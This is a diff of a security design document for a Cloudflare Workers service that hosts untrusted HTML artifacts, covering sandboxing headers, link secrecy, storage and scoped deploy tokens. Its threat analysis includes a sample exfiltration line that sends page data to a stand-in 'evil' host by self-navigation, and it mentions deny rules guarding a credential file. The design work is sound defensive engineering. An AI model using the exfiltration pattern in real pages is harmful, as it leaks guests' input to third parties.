@@ -1,32 +1,47 @@
 ---
 id: R-0003
 task: T-0011
-title: INIT-003 increment 1 design and a scoped Cloudflare deploy credential
+title: INIT-003 increment 1 design and scoped Cloudflare deploy credentials
 author: architect
 date: 2026-12-02
-revision: 1
+revision: 2 (after T-0011 verification r1)
 status: design proposal (informs founder decisions; is not a decision)
 aps: [AP-009, AP-002, AP-008, AP-012, AP-017, AP-024, AP-025]
 ---
 
-# R-0003 INIT-003 increment 1: design and deploy credential
+# R-0003 INIT-003 increment 1: design and deploy credentials
+
+## Revision history
+
+| Rev | Change |
+| --- | --- |
+| 1 | First design. Verification failed for three reasons: (B1) it missed per-Worker account tokens and understated what a legacy token can do; (B2) one credential reached prod from unreviewed dev code; (B3) it overstated guest-data isolation. |
+| 2 | B1: per-Worker **Editor** tokens (§3.1) and a corrected leak table (§3.3). B2: separate dev and prod **accounts**; the prod credential exists only in a `main`-only GitHub environment (§3.2, §3.4). B3: narrowed guarantees, a list of what is not guaranteed, the sandbox reduced to `allow-scripts`, a fail-closed header invariant, and test requirements (§1.5, §7). Also: R2 checkout and D1 `batch` atomicity are now documented (old Q1 and Q4 closed); link minting is reconciled with hash-only storage (§1.4). |
 
 ## 0. Summary
 
-- **Two Workers, two origins.** `spectral-api` is the control plane: one `publishArtifact` capability with HTTP and MCP adapters, plus D1 and R2 bindings. `spectral-view` is the artifact origin. It serves artifact bytes and the self-hosted UI SDK, has **no storage bindings**, and reads through one RPC method on a service binding.
-- **Isolation does not depend on the origin alone.** `workers.dev` is on the Public Suffix List, so `<account>.workers.dev` is one *site*: dev API and dev viewer are cross-origin but **same-site**. Three things stop untrusted artifact HTML from acting with API authority, and none of them depends on site separation:
-  1. The API uses no cookies. Agents send `Authorization: Bearer`, which browsers never attach automatically.
-  2. Every artifact response carries `Content-Security-Policy: sandbox allow-scripts …` without `allow-same-origin`, so the document runs in an opaque origin.
-  3. `connect-src 'none'` and `form-action 'none'`.
-- **Storage:** R2 for immutable per-version HTML blobs, D1 for metadata (artifacts, versions, links). Not KV: it is eventually consistent, and increment 2 needs version conflicts.
-- **Links:** `https://<artifact-origin>/a/<26-char base32, 130-bit random>`. Only `SHA-256(linkId)` is stored. Links are a separate table from artifacts, so increment 3 can revoke or rotate guest links without changing artifact identity.
-- **Credential:** one **account API token** (`cfat_`, not tied to the founder's user) with exactly **Account › Workers Scripts Edit** and **Account › D1 Edit** on one account, **no zone, user, billing, membership, token or DNS permissions**, and a 90-day expiry. Agents use it only through a new `scripts/agent-deploy` wrapper with fixed subcommands (the FDN-007 pattern). Prod deploys build from a clean `origin/main` export.
-- **The main residual risk:** Workers Scripts Edit cannot be scoped to individual Workers. A leaked token can replace any Worker in the account, and through bindings it can reach any R2 bucket or D1 database in that account. That is why the founder must decide **which account** (decision 1).
-- **DIS-006:** self-host pinned `@ui-sdk/web` versions under `/_sdk/` on the artifact origin as Workers static assets. Static-asset requests are free. A module script loaded from a sandboxed (opaque-origin) document needs `Access-Control-Allow-Origin: *` on the SDK files.
-- **Cost:** about **$0.85/month** (the already-approved speck.page registration). Everything else fits the Workers Free plan, the R2 free tier and the D1 free tier at dogfood scale. Arithmetic is in §6.
-- **First task deploys to `workers.dev` only.** No DNS and no prod domain.
+- **Workers.** Two Workers per environment:
+  - `spectral-api` is the control plane. It holds one `publishArtifact` capability with HTTP and MCP adapters, and its D1 and R2 bindings.
+  - `spectral-view` is the artifact origin. It has no storage bindings and reads through one RPC method.
+- **Two Cloudflare accounts (founder decision 1).**
+  - **Prod** is the existing account that holds `speck.page`.
+  - **Dev** is a new free account used only on `workers.dev`.
+  
+  Separate accounts are needed because any Worker can be deployed with bindings to *any* storage in its account, with no permission on that storage [V]. Within one account, dev code could therefore always reach prod data. Two accounts also put dev artifacts on a different *site* from prod.
+- **Two credentials, both account API tokens with Workers *Editor* on named Workers only, plus D1 Write in their own account:**
 
-Sources were retrieved on 2026-12-02 unless noted. **[V]** marks a verified fact with its source, **[I]** an inference, **[A]** an assumption, and **[R]** a recommendation.
+  | Credential | Workers | Lives | Runs |
+  | --- | --- | --- | --- |
+  | Dev | Editor on `spectral-api-dev`, `spectral-view-dev` | Locally, used through `scripts/agent-deploy` | Worktree code |
+  | Prod | Editor on `spectral-api`, `spectral-view` | **Only** as a secret of a GitHub environment that only `main` can use | Merged code |
+
+  No credential is account-wide over Workers. Neither can create or delete Workers, and neither has zone, DNS, billing, member or token permissions.
+- **Isolation, stated narrowly (§1.5).** Artifact pages get **no API authority**. They cannot read other origins' data, and they have **no fetch, XHR, WebSocket, beacon, form, frame, popup or worker channel**. They **can still navigate themselves**, and a navigation can carry data out: anything the page holds, including what a guest types into it. Increment 1 accepts this (decision 7) because artifacts hold only what the publisher put in them, and the platform injects nothing.
+- **Fail-closed invariant:** every viewer response that is not an SDK asset (200, 404, 405, 500, HEAD) carries the full security header set. Tasks B and C test navigation, routing and failure paths explicitly.
+- **DIS-006:** self-host pinned `@ui-sdk/web` under `/_sdk/` as static assets, with no redirects (`html_handling: "none"`), a file-type allow-list, and `Access-Control-Allow-Origin: *` on `/_sdk/*` only.
+- **Cost:** about **$0.85/month** (the approved domain). R2 needs a subscription checkout in each account first (decision 4).
+
+**Key to labels.** **[V]** marks a verified fact; its source was retrieved 2026-12-02 unless stated. **[I]** marks an inference, **[A]** an assumption and **[R]** a recommendation.
 
 ## 1. Architecture
 
@@ -45,54 +60,65 @@ Sources were retrieved on 2026-12-02 unless noted. **[V]** marks a verified fact
                                                    └───────────────────────────┘
 ```
 
-- **`spectral-api`** routes:
-  - `POST /v1/artifacts`: publish.
-  - `GET /v1/artifacts/{artifactId}`: metadata and view URL.
-  - `POST /mcp`: MCP Streamable HTTP, stateless.
-  - `GET /healthz`.
-  
-  It returns **no** `Access-Control-Allow-Origin`. Agents are not browsers and need no CORS, and its absence stops any browser page from reading API responses.
-- **`spectral-view`** routes:
-  - `GET /a/{linkId}`: artifact HTML.
-  - `GET /_sdk/...`: static assets.
-  - `GET /robots.txt`: `Disallow: /`.
-  - Anything else: 404.
-  
-  It calls `env.API.resolve(linkId)` on a named `WorkerEntrypoint` of `spectral-api`. Service bindings let "one Worker … call into another, without going through a publicly-accessible URL" [V: https://developers.cloudflare.com/workers/runtime-apis/bindings/service-bindings/rpc/].
-- **Why the split [R]:** AP-008 requires a separate boundary for untrusted generated content. The viewer never executes artifact code; it only streams bytes. Removing its storage bindings is still defense in depth: a viewer bug (path handling, header injection) cannot write or enumerate storage. The cost is one extra entrypoint. Giving the viewer read-only R2/D1 bindings directly is acceptable if the RPC adds friction. That is an implementation choice, not a founder decision. R2 and D1 bindings have no read-only mode, which is why I prefer RPC [I].
-- **Both Workers set `"preview_urls": false`.** With `workers_dev` enabled, Version URLs are enabled by default [V: https://developers.cloudflare.com/workers/versions-and-deployments/version-urls/]. Each one is an extra hostname on the same site that serves the same code, so turning them off keeps the origin inventory to exactly two per environment.
-- **R2 public access (`r2.dev`) stays off.** Blobs are reachable only through the viewer. `r2.dev` is itself a public suffix [V: PSL, below].
+**`spectral-api` routes:**
+
+- `POST /v1/artifacts`: publish.
+- `GET /v1/artifacts/{artifactId}`: metadata, with no view URL (§1.4).
+- `POST /mcp`: MCP Streamable HTTP, stateless.
+- `GET /healthz`.
+
+It sends no `Access-Control-Allow-Origin` and no `Set-Cookie` on any response.
+
+**`spectral-view` routes:**
+
+- `GET|HEAD /a/{linkId}`: the artifact.
+- `GET|HEAD /_sdk/...`: static assets.
+- `GET|HEAD /robots.txt`: `Disallow: /`.
+- Any other method: 405.
+- Any other path: 404.
+
+It reads with `env.API.resolve(linkId)` on a named `WorkerEntrypoint`. Service bindings let "one Worker … call into another, without going through a publicly-accessible URL" [V: https://developers.cloudflare.com/workers/runtime-apis/bindings/service-bindings/rpc/].
+
+**Why the split [R]:**
+
+- AP-008 requires a separate boundary for untrusted content.
+- A viewer bug cannot write or enumerate storage.
+- R2 and D1 bindings have no read-only mode [I].
+
+**Other settings:**
+
+- Both Workers set `"preview_urls": false`. With `workers_dev` enabled, Version URLs are on by default [V: https://developers.cloudflare.com/workers/versions-and-deployments/version-urls/], and each is an extra hostname.
+- R2 public access (`r2.dev`) stays off.
 
 ### 1.2 Capability core and adapters (AP-009)
 
-The core is one module with no transport types. Both adapters call the same function:
-
 ```ts
 publishArtifact(
-  input: { title: string; html: string },          // validated in the core
-  ctx:   { principal: AgentPrincipal; now: Date; store: ArtifactStore }
-): Promise<Result<{ artifactId: string; version: 1; viewUrl: string },
+  input: { title: string; html: string },
+  ctx:   { principal: AgentPrincipal; now: Date; store: ArtifactStore; viewBase: URL }
+): Promise<Result<{ artifactId: string; version: 1; viewUrl: string },  // viewUrl returned only here (§1.4)
                   ValidationError | Unauthorized>>
 getArtifact(input: { artifactId: string }, ctx): Promise<Result<ArtifactMeta, NotFound | Unauthorized>>
 ```
 
-- **Validation (core):**
-  - `html` is at most 1,048,576 UTF-8 bytes.
-  - `title` is 1–200 code points.
-  - The content type is fixed to `text/html; charset=utf-8`.
-  
-  These are the same limits as the T-0004 task, so the pilot's tests can be reused.
-- **Authorization (core):** every call needs an `AgentPrincipal`. The HTTP adapter resolves it from `Authorization: Bearer <publish key>`, and so does the MCP adapter (the same header on the Streamable HTTP request). The Worker compares SHA-256 of the presented key against a secret allow-list (`PUBLISH_KEY_HASHES`, one entry per agent, labelled). This is not increment 3's human sign-in. It exists so that a public endpoint cannot be used by anyone to host HTML (phishing) on the product's domain. Decision 4.
-- **MCP adapter [R]:** `createMcpHandler` from the Cloudflare Agents SDK "creates a callable stateless MCP request handler from an MCP SDK v2 server factory" and needs no Durable Object, protocol session or WebSocket [V: https://developers.cloudflare.com/agents/model-context-protocol/apis/handler-api/]. One tool, `publish_artifact`, returns `structuredContent`, as in the T-0004 pilot. Risk: `agents` is at 0.34.1 and `@modelcontextprotocol/server` at 2.4.0 on npm [V: registry.npmjs.org, 2026-12-02], so expect churn. Keep the adapter thin so swapping it is cheap.
-- **HTTP adapter:** a plain `fetch` handler with a small router. No framework in increment 1. The runtime framework is still open (AGENTS.md), and two routes don't need one.
+- **Validation** happens in the core. `html` must be at most 1,048,576 UTF-8 bytes, and `title` 1–200 code points; these are the T-0004 limits. The content type is fixed to `text/html; charset=utf-8`.
+- **Authorization:**
+  - Each call needs an `AgentPrincipal`.
+  - Both adapters resolve it from `Authorization: Bearer <publish key>`.
+  - The key's SHA-256 is checked against the Worker secret `PUBLISH_KEY_HASHES`.
+  - This exists so a public endpoint cannot host phishing HTML (decision 6). It is not increment 3's human sign-in.
+- **MCP adapter:**
+  - It uses `createMcpHandler`, which "creates a callable stateless MCP request handler from an MCP SDK v2 server factory" and needs no Durable Object or session [V: https://developers.cloudflare.com/agents/model-context-protocol/apis/handler-api/].
+  - Its package versions are `agents` 0.34.1 and `@modelcontextprotocol/server` 2.4.0 [V: registry.npmjs.org]. Expect churn, so keep the adapter thin.
+- **HTTP adapter:** a plain `fetch` handler, with no framework. The framework choice is still open per AGENTS.md.
 
 ### 1.3 Storage (AP-014)
 
 | Store | Holds | Why |
 | --- | --- | --- |
-| **R2** bucket `spectral-artifacts-<env>` | `artifacts/<artifactId>/v<n>.html`, immutable | Blob store. Egress is free [V: https://developers.cloudflare.com/r2/pricing/]. Immutable per-version keys make increment 2 (versions, rollback) an additive change. |
-| **D1** database `spectral-<env>` | `artifacts`, `versions`, `links` | Relational and transactional, enough for increment 2's version conflicts. The free plan allows 10 databases [V: https://developers.cloudflare.com/d1/platform/pricing/]. |
-| KV | not used | Eventually consistent, so it is a poor fit for publish-then-view and for increment 2's optimistic concurrency [I]. Not used, which keeps it off the token. |
+| **R2** `spectral-artifacts` (one per account) | `artifacts/<artifactId>/v<n>.html`, immutable | Free egress [V: https://developers.cloudflare.com/r2/pricing/]. Immutable per-version keys suit increment 2. |
+| **D1** `spectral` (one per account) | `artifacts`, `versions`, `links` | Transactional. The free plan allows 10 databases [V: https://developers.cloudflare.com/d1/platform/pricing/]. |
+| KV | not used | Eventually consistent [I]. |
 
 ```sql
 CREATE TABLE artifacts (id TEXT PRIMARY KEY, title TEXT NOT NULL, current_version INTEGER NOT NULL,
@@ -105,38 +131,46 @@ CREATE TABLE links     (link_hash TEXT PRIMARY KEY, artifact_id TEXT NOT NULL RE
                         created_at TEXT NOT NULL, revoked_at TEXT);
 ```
 
-- **Publish order:** write the R2 object first, then insert the D1 rows in one `batch`. A failure leaves at worst an orphan blob that nothing points to, never a row pointing at a missing blob. D1 `batch` atomicity is something I believe but did not verify in this task: **open question Q4**, checked in task 1.
-- **Fallback [R]:** a D1-only design fits (maximum row or BLOB size 2,000,000 bytes [V: https://developers.cloudflare.com/d1/platform/limits/] against our 1 MiB limit). It would avoid R2 if enabling R2 turns out to need a payment method (Q1). But the free plan's 500 MB per-database limit [V: same page] would fill after about 2,500 versions of 200 KB. Use it only as a stopgap.
+- **Publish order:**
+  1. Put the R2 object.
+  2. Insert `artifacts`, `versions` and `links` in one D1 `batch()`.
+  
+  D1 `batch()` "runs the statements in order in one SQLite transaction … If a statement fails or D1 cannot commit the transaction, none of the changes in the batch take effect" [V: https://developers.cloudflare.com/d1/worker-api/d1-database/]. The worst case is therefore an orphan blob, never a dangling row.
+- **R2 requires a subscription.** "You need a Cloudflare account with an R2 subscription. If you do not have one … Complete the checkout flow to add an R2 subscription … R2 is free to get started with included free monthly usage. You are billed for your usage on a monthly basis" [V: https://developers.cloudflare.com/r2/get-started/]. The docs do not say whether checkout requires entering a payment method. The free allowance is not a spending cap. This is decision 4.
+- **Fallback if decision 4 is "no":** store the HTML in D1 (a `versions.html` column). The maximum row or BLOB size is 2,000,000 bytes, and each database is limited to 500 MB on Free [V: https://developers.cloudflare.com/d1/platform/limits/]. That is about 2,500 versions of 200 KB. Treat it as a stopgap, kept behind the same `ArtifactStore` interface so moving to R2 later changes only the adapter.
 
-### 1.4 Unguessable link scheme
+### 1.4 Link scheme and the view URL
 
-- `linkId` = 130 bits from `crypto.getRandomValues`, encoded as 26 characters of lowercase Crockford base32. Lowercase base32 survives case-folding and is readable aloud. At 2^130 possibilities, guessing is infeasible at any request rate [I].
-- **The URL** is `https://<artifact-origin>/a/<linkId>`. The internal `artifactId` (UUIDv7) never appears in public URLs.
-- **Storage:** D1 stores only `SHA-256(linkId)`. A D1 dump or a leaked token's SQL access therefore does not reveal working links.
-- **Lookup:** the viewer hashes the incoming id and looks it up. Unknown and revoked ids return the same 404 with no timing-relevant branch, so the response is not an oracle.
-- **Leak paths, closed by headers (§1.5):**
-  - `Referrer-Policy: no-referrer`: the link does not reach third parties.
-  - `X-Robots-Tag: noindex, nofollow` and `robots.txt`.
-  - `Cache-Control: no-store`: shared caches don't keep a capability URL, and increment 2 rollbacks take effect immediately.
-- **Not foreclosed:** a link can later pin a version, be revoked, or require sign-in (increment 3) without changing artifact identity.
+- **Format:**
+  - `linkId` is 130 bits from `crypto.getRandomValues`, written as 26 characters of lowercase Crockford base32.
+  - The URL is `https://<artifact-origin>/a/<linkId>`.
+  - The internal `artifactId` (UUIDv7) never appears in public URLs.
+- **Only `SHA-256(linkId)` is stored.** The plaintext link exists in exactly one place: the publish response.
+  - `publishArtifact` mints the link inside the same D1 batch and returns `viewUrl` once.
+  - `getArtifact` returns metadata and link status (created and revoked timestamps), **never a URL**. The server cannot reconstruct one.
+  - A publisher who loses the URL republishes. Re-minting links is increment 3 (guest links).
+- **Logging rule:**
+  - Never log a full `/a/<linkId>` path or a `viewUrl`.
+  - The viewer logs at most `link_hash[0:8]`.
+  - Leave Workers invocation and request logging off for `spectral-view` unless the founder accepts that Cloudflare-side logs may hold capability URLs [I].
+- **Lookup:** unknown, revoked and malformed ids all return the same 404 (§1.5 invariant).
+- **Headers:** `Referrer-Policy: no-referrer`, `X-Robots-Tag: noindex, nofollow` and `Cache-Control: no-store` keep links out of referrers, indexes and shared caches.
 
-### 1.5 Boundary between the API origin and the artifact origin
+### 1.5 API origin and artifact origin: what is guaranteed
 
-**Facts that shape it:**
+**Facts:**
 
-- [V] `workers.dev` is in the **PRIVATE DOMAINS** section of the Public Suffix List (Cloudflare's block, alongside `pages.dev` and `r2.dev`) [https://publicsuffix.org/list/public_suffix_list.dat, retrieved 2026-12-02]. The registrable domain ("site") of `spectral-api-dev.<sub>.workers.dev` is therefore `<sub>.workers.dev`. Every Worker in one account shares that site: same-site, cross-origin.
-- [V] Worker hostnames take the form `<worker-name>.<account-subdomain>.workers.dev` [https://developers.cloudflare.com/workers/configuration/routing/workers-dev/].
-- [V] `speck.page` is not on the PSL. FDN-003 already notes a PSL submission before public launch if artifacts move to per-artifact subdomains.
+- [V] `workers.dev` is in the PRIVATE section of the Public Suffix List [https://publicsuffix.org/list/public_suffix_list.dat]. The site of `x.<sub>.workers.dev` is therefore `<sub>.workers.dev`, and all Workers in **one account** are same-site but cross-origin. Hostnames have the form `<worker>.<account-subdomain>.workers.dev` [V: https://developers.cloudflare.com/workers/configuration/routing/workers-dev/].
+- With two accounts (decision 1), the dev site is `<devsub>.workers.dev` and the prod site is `<prodsub>.workers.dev`. They are different sites [I, from the PSL rule]. `speck.page` is not on the PSL.
 
-**Artifact response headers (`spectral-view`, every `/a/*` response):**
+**Viewer security header set.** These headers go on every response except `/_sdk/*`, and are set in Worker code. `_headers` applies to static-asset responses only [V: https://developers.cloudflare.com/workers/static-assets/headers/], so it cannot cover `/a/*`.
 
 ```http
-Content-Type: text/html; charset=utf-8
-Content-Security-Policy: sandbox allow-scripts allow-forms allow-popups allow-modals allow-downloads;
-  default-src 'none'; script-src 'unsafe-inline' https://<artifact-origin>/_sdk/;
-  style-src 'unsafe-inline' https://<artifact-origin>/_sdk/; img-src data: blob: https://<artifact-origin>/_sdk/;
-  font-src data: https://<artifact-origin>/_sdk/; media-src data: blob:; connect-src 'none'; form-action 'none';
-  frame-src 'none'; worker-src 'none'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'
+Content-Security-Policy: sandbox allow-scripts; default-src 'none';
+  script-src 'unsafe-inline' https://<artifact-origin>/_sdk/; style-src 'unsafe-inline' https://<artifact-origin>/_sdk/;
+  img-src data: blob: https://<artifact-origin>/_sdk/; font-src data: https://<artifact-origin>/_sdk/;
+  media-src data: blob:; connect-src 'none'; form-action 'none'; frame-src 'none'; worker-src 'none';
+  object-src 'none'; base-uri 'none'; frame-ancestors 'none'
 Referrer-Policy: no-referrer
 X-Content-Type-Options: nosniff
 X-Robots-Tag: noindex, nofollow
@@ -145,277 +179,385 @@ Cross-Origin-Opener-Policy: same-origin
 Permissions-Policy: camera=(), microphone=(), geolocation=(), usb=(), payment=(), clipboard-read=()
 ```
 
-(The CSP is a single header line. It is wrapped here for reading.)
+The CSP is one header line, wrapped here for reading.
 
-**Why artifact content cannot read API cookies or call the API with a user's authority:**
+**The sandbox is reduced to `allow-scripts` only.** Revision 1 also granted `allow-forms`, `allow-popups`, `allow-modals` and `allow-downloads`; all are removed. Without `allow-popups`, `window.open` and `target=_blank` cannot create new browsing contexts [I, from the HTML sandboxing flags: https://html.spec.whatwg.org/multipage/browsers.html#sandboxing]. Without `allow-same-origin`, the document "is treated as being from a special origin that always fails the same-origin policy" [V: https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Elements/iframe]. The CSP `sandbox` directive applies this to the response itself, and it works only as an HTTP header, not in `<meta>` [V: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy/sandbox]. Our Worker sets the header, so artifact HTML cannot remove it.
 
-1. **There is no ambient authority to steal.** The API authenticates only with an `Authorization: Bearer` header supplied explicitly by an agent's HTTP or MCP client. Browsers never attach it automatically. The API sets no cookies, and Workers on `workers.dev` set none for us [I: nothing in our code sets `Set-Cookie`]. CSRF and cookie riding therefore have nothing to ride, even though dev API and dev viewer are same-site.
-2. **The artifact document has an opaque origin.** The CSP `sandbox` directive "enables a sandbox for the requested resource similar to the `<iframe>` sandbox attribute … enforcing a same-origin policy". It works only in the HTTP header, not in `<meta>` [V: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy/sandbox]. Without `allow-same-origin`, "the resource is treated as being from a special origin that always fails the same-origin policy (potentially preventing access to data storage/cookies …)" [V: https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Elements/iframe]. The header is set by our Worker, not by the artifact author, so artifact HTML cannot remove it. The artifact therefore cannot read `document.cookie` or storage of the artifact origin, and it cannot read *other* artifacts: they are other URLs on an origin it does not share, and the viewer sends no CORS headers on `/a/*`.
-3. **It cannot reach the network.** With `connect-src 'none'`, `fetch`, XHR, WebSocket and EventSource are blocked. With `form-action 'none'`, form submissions are blocked. Even if they were allowed, a request to the API would carry no credentials (point 1) and the response would be unreadable (no CORS).
-4. **It cannot frame or be framed.** `frame-src 'none'` and `frame-ancestors 'none'`. Popups cannot escape the sandbox because `allow-popups-to-escape-sandbox` is not granted.
-5. **For increment 3, not foreclosed but constrained [R]:** when human sign-in adds cookies, the control plane must sit on a custom domain that is *neither* under `speck.page` *nor* on `workers.dev`, because any dev artifact on `<sub>.workers.dev` is same-site with every API there. Session cookies would use the `__Host-` prefix (Secure, no `Domain`, `Path=/`), "only sent to the host that set them, and not to any other host on the domain" [V: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie], plus `SameSite=Lax` or stricter. **Rule for increment 1: never set a cookie on any `workers.dev` host.**
+**What the design guarantees.** Each guarantee is tested in Task B (§7).
 
-**Residual channels, accepted:**
+| # | Guarantee | Enforced by |
+| --- | --- | --- |
+| G1 | **No API authority.** An artifact cannot make a request that the API treats as authenticated. | The API authenticates only with a bearer header held by agent clients. Browsers never attach it automatically. No cookies exist for any Spectral host, and the API never sets them. A navigation or request to the API from an artifact is therefore anonymous. |
+| G2 | **No reading of other data.** The artifact cannot read cookies or storage of the artifact origin, other artifacts, or API responses. | Opaque origin. No ACAO on `/a/*` or the API. Unguessable link ids. |
+| G3 | **No programmatic network channel.** fetch, XHR, WebSocket, EventSource, `sendBeacon` and `<a ping>` are blocked by `connect-src 'none'`. Form submission is blocked by `form-action 'none'`. Frames are blocked by `frame-src 'none'` and `frame-ancestors 'none'`. Workers are blocked by `worker-src 'none'`. Popups are blocked because `allow-popups` is absent. Subresources are limited to `/_sdk/`, `data:` and `blob:`. | CSP and sandbox |
+| G4 | **Fail-closed headers.** No response from `spectral-view` other than `/_sdk/*` lacks the header set above. This covers 200, 404, 405, 500 and HEAD. Non-200 bodies are fixed text, never artifact bytes. | One `withSecurityHeaders()` wrapper around the whole handler, including the top-level `catch` (§7 Task B tests) |
 
-- Top-level self-navigation (`location = 'https://evil/?d=…'`) and DNS prefetch can carry data out. The only data the artifact has is its own content and its own link, both already known to its author. A guest's IP is visible to whoever the artifact navigates to, but only after the guest's click or a scripted navigation. Accepted for increment 1 [I].
-- `'unsafe-inline'` scripts are necessary: artifacts are single-file HTML. Isolation rests on points 1–4, not on script restriction.
-- **Opaque origins break `localStorage`/`sessionStorage` and cookies inside artifacts [I].** That fits increment 1, which has no living state; "living artifacts" are a later objective. Task 1's browser test records how a sample artifact behaves.
+**What it does not guarantee:**
+
+- **N1: top-level self-navigation.** Script can set `location`, `<meta http-equiv=refresh>` is not blocked when scripts are allowed, and a guest can click a link. Any of these can carry data in a URL to any server. CSP has no navigation directive the design can rely on [I]. Exfiltratable data is **whatever the page holds**: its own source and link, browser fingerprint data, and **anything a guest types or pastes into it**.
+- **N2: resource hints and DNS prefetch.** CSP source lists govern prefetch and preconnect, but browser DNS-prefetch behaviour varies. The design does not rely on them as a boundary.
+- **N3: requests into `/_sdk/`.** These can carry data in the path or query string, but only to our own static assets. They are not logged (§1.4 rule), and the path space never redirects (§4).
+
+**Increment 1 decision (decision 7) [R]: accept N1–N3.**
+
+- Increment 1 artifacts are public-by-link pages that contain only what their publisher put in them.
+- The platform puts nothing else into an artifact document: no cookies, tokens, guest identity or platform data.
+- A guest typing into an artifact is in the same position as typing into any web page whose author they do not know.
+
+**Revisit before** living artifacts with shared state, private artifacts or human sign-in (increment 3). Options then:
+
+- An interstitial or platform frame that states the author.
+- Per-artifact subdomains under a PSL-listed `speck.page`.
+- Restricting navigations via a wrapping frame.
+
+**Increment 3 constraint, not foreclosed:**
+
+- The control plane with cookies must live on a custom domain that is neither under `speck.page` nor on `workers.dev`.
+- Session cookies use `__Host-`, which are "only sent to the host that set them" [V: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie], plus `SameSite`.
+- G1 depends on there being no ambient credentials, not on `SameSite` or on site separation. Increment 3 must re-establish it explicitly, for example with CSRF tokens and an `Origin` check.
+- **Rule for increment 1:** never set a cookie on any `workers.dev` or `speck.page` host.
+
+**Known side effect [I]:** in an opaque origin, `localStorage` and cookies inside artifacts fail. That is acceptable for increment 1, which has no living state.
 
 ## 2. Environments
 
-| Env | API origin | Artifact origin | D1 / R2 | DNS |
-| --- | --- | --- | --- | --- |
-| dev | `spectral-api-dev.<sub>.workers.dev` | `spectral-view-dev.<sub>.workers.dev` | `spectral-dev` / `spectral-artifacts-dev` | none |
-| prod (later) | decision 3; recommended for increment 1: `spectral-api.<sub>.workers.dev` | `speck.page` (Workers Custom Domain) | `spectral-prod` / `spectral-artifacts-prod` | created by Cloudflare when the custom domain is added |
+| Env | Account | API origin | Artifact origin | D1 / R2 | DNS |
+| --- | --- | --- | --- | --- | --- |
+| dev | **new dev account** | `spectral-api-dev.<devsub>.workers.dev` | `spectral-view-dev.<devsub>.workers.dev` | `spectral` / `spectral-artifacts` in the dev account | none |
+| prod | existing account (holds `speck.page`) | decision 5; recommended `spectral-api.<prodsub>.workers.dev` | `speck.page` (Custom Domain) | `spectral` / `spectral-artifacts` in the prod account | created by Cloudflare when the Custom Domain is attached |
 
-- **The `<sub>` account subdomain** is set once in the dashboard: `<YOUR_ACCOUNT_SUBDOMAIN>.workers.dev` [V: workers-dev page above]. That is a founder action, and it is free.
-- **Browser Integrity Check:** all requests to a `workers.dev` hostname pass through it, and it cannot be turned off there. Some default library `User-Agent`s get **error 1010 before the Worker runs** [V: workers-dev page]. Agents' HTTP and MCP clients must send a descriptive `User-Agent`. Task 1 tests this. If an agent's MCP client is rejected, that is a reason to move the API to a custom domain early.
-- **Prod DNS (do not create now):**
-  - A Workers Custom Domain on the apex `speck.page`: "Cloudflare will create DNS records and issue necessary certificates on your behalf". Custom Domains "do not support wildcard DNS records" [V: https://developers.cloudflare.com/workers/configuration/routing/custom-domains/]. Per-artifact subdomains would therefore need a route plus a proxied wildcard record later. Not in increment 1.
-  - Optional `www.speck.page` → apex: a proxied placeholder record (`AAAA 100::`) plus a redirect rule [V: same page].
-  - [R] Because this domain hosts untrusted content and sends no mail, add anti-spoofing records when the zone gets DNS: TXT `v=spf1 -all`, TXT `_dmarc` `v=DMARC1; p=reject`, and a null MX (`0 .`). This is general email-security practice, not a Cloudflare-specific claim.
-- **The founder attaches the custom domain once in the dashboard,** so the agent token needs no zone permissions (§3). Whether `wrangler deploy` leaves a dashboard-added Custom Domain alone when the config has no `routes` is **open question Q2**. Docs show that a dashboard change *is* overwritten in the analogous `workers_dev` case: "the `workers.dev` route will be re-enabled the next time you deploy" [V: workers-dev page].
+- **Subdomains:** each account's `<sub>` is set once in the dashboard [V: workers-dev page].
+- **Browser Integrity Check:** it applies to every `workers.dev` request and cannot be turned off. Some default library User-Agents get **error 1010 before the Worker runs** [V: same page]. Agent clients must send a descriptive User-Agent, and Task A tests this.
+- **Prod DNS.** Do not create any of this now.
+  - The Custom Domain `speck.page` on `spectral-view`: "Cloudflare will create DNS records and issue necessary certificates on your behalf". Custom Domains do not support wildcards [V: https://developers.cloudflare.com/workers/configuration/routing/custom-domains/].
+  - Optional `www`: a proxied `AAAA 100::` record plus a redirect rule [V: same page].
+  - [R] Anti-spoofing records, because the domain sends no mail: TXT `v=spf1 -all`, `_dmarc` with `v=DMARC1; p=reject`, and a null MX `0 .`. This is general email practice.
+- **Custom Domain attachment.** Adding, updating or removing Routes or Custom Domains needs "`Editor` access to the Worker and `Workers Routes Write` permission for every affected zone". After that, "you can deploy new Worker versions with only `Editor` access, as long as the deployment does not add, update, or remove that connection" [V: https://developers.cloudflare.com/workers/authorization/workers/]. The founder attaches the domain once (Task D). The prod config carries no `routes`.
 
 ## 3. Credential design
 
-### 3.1 Token
+### 3.1 Per-Worker Editor tokens (B1)
 
-| Field | Value |
-| --- | --- |
-| Type | **Account API token** (prefix `cfat_`). These "act as service principals with their own specific set of permissions" and suit CI/CD; Workers and D1 are listed as compatible [V: https://developers.cloudflare.com/fundamentals/api/get-started/account-owned-tokens/]. Being account-owned, it cannot carry User permissions and keeps working without the founder's user session. |
-| Name | `spectral-agent-deploy` |
-| Permissions | **Account › Workers Scripts Edit**, **Account › D1 Edit**. Nothing else. |
-| Resources | Account: the one account chosen in decision 1. Zones: none. |
-| Expiry | 90 days ("Token expiration" field [V: https://developers.cloudflare.com/fundamentals/api/get-started/create-token/]). The founder rotates it: create the new token, replace the file, revoke the old one. A reminder is an executive-log item. |
-| IP filtering | None for now [R]. "Client IP Address Filtering" exists [V: create-token page], but a home IP is usually dynamic. Revisit if deploys move to a fixed egress. |
-| Storage | `~/.config/spectral-plane/cloudflare-deploy.json` (`{"account_id": …, "token": …}`, mode 0600), written by the founder. It is already covered by the existing harness denies on `*.config/spectral-plane/*` (shell) and `~/.config/spectral-plane/*` (read and edit). |
+[V] Cloudflare documents Workers roles that can be granted "across all Workers in the account or only to selected Workers", to members and to API tokens [https://developers.cloudflare.com/workers/authorization/workers/; announced https://developers.cloudflare.com/changelog/post/2026-09-15-granular-worker-permissions/]. On the same authorization page:
 
-**Permission names:**
